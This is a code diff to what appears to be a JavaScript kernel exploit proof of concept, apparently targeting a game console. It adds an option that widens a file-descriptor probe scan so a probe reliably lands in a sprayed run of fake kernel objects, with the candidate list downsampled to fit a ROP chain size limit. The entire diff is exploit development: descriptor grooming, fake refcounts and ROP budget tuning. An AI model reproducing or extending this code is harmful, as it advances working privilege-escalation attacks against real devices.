@@ -14,6 +14,13 @@ globalThis.FD17_REALIGN = (globalThis.FD17_REALIGN !== false);
 // "staleness ~7" pattern). Dup totals and the 8220 grand total are unchanged.
 // Requires FD17_REALIGN on. Set globalThis.FD17_FRESH=true to enable.
 globalThis.FD17_FRESH = (globalThis.FD17_FRESH === true);
+// A/B (default OFF = MotoSquid-exact 8 residue candidates). ON re-adds the
+// probe714 dense pitch-40 band over the full dup range so one R16 probe always
+// lands in the 44-fd kfake run wherever it aligned, catching off-residue
+// landings the 8 residues structurally miss. R16 fcntl READS only — no dups, no
+// groom change; the 8220 grand total and all bounds stay invariant. Downsampled
+// to P756_MAX_CANDS to stay under the R16 ROP limit (0x7000 B; ceiling ncand 182).
+globalThis.P756_WIDEN_SCAN = globalThis.P756_WIDEN_SCAN || false;
 globalThis.POC_ROUNDS = P756_ROUNDS;
 globalThis.POC_QUIET = false;
 
@@ -83,6 +90,7 @@ const P756_RET_HOME = 0x484f4d45n;
 const P756_RELOC_VAL = 0x12345679n;
 const P756_RUNLEN = 44;
 const P756_PROBE_PITCH = 40;
+const P756_MAX_CANDS = 160;   // R16 fcntl sweep cap: 144 B/call, ceiling 182 (0x7000); 180 ran clean on-console, ROP_TOO_LONG only at ~215.
 const P756_FAKE_REFCOUNT = 0x10;
 const P756_FAKE_OFF = 0x100;
 const P756_FAKE_OFF2 = 0x200;
@@ -392,6 +400,23 @@ function p756FindTablePage(c2, q) {
     for (let k = 0; k < 49; k++) {
       const num = k * 0x4000 + s - 8;
       if (num >= 0 && (num % 0x30) === 0) pushFd(num / 0x30);
+    }
+    if (globalThis.P756_WIDEN_SCAN) {
+      // kfake lands as a contiguous ascending RUNLEN(44)-fd run with an
+      // unpredictable start; the 8 residues only hit when it starts on-grid.
+      // Pitch(40) < RUNLEN(44) => one probe always lands in the run. R16's
+      // slot-recovery (hit = candFd - slot) reconstructs the start. Keep every
+      // residue (exact-alignment fast path) and uniformly downsample the band to
+      // the ROP budget.
+      const nResidue = cands.length;
+      for (let fd = q.firstDup; fd <= q.lastDup; fd += P756_PROBE_PITCH) pushFd(fd);
+      if (cands.length > P756_MAX_CANDS) {
+        const band = cands.slice(nResidue);
+        const keep = Math.max(1, P756_MAX_CANDS - nResidue);
+        const step = band.length / keep;
+        cands.length = nResidue;
+        for (let j = 0; j < keep; j++) cands.push(band[Math.floor(j * step)]);
+      }
     }
     if (cands.length === 0) continue;
     const cand = { pg, s, fp: bestfp, count: bestcount, total, cands };
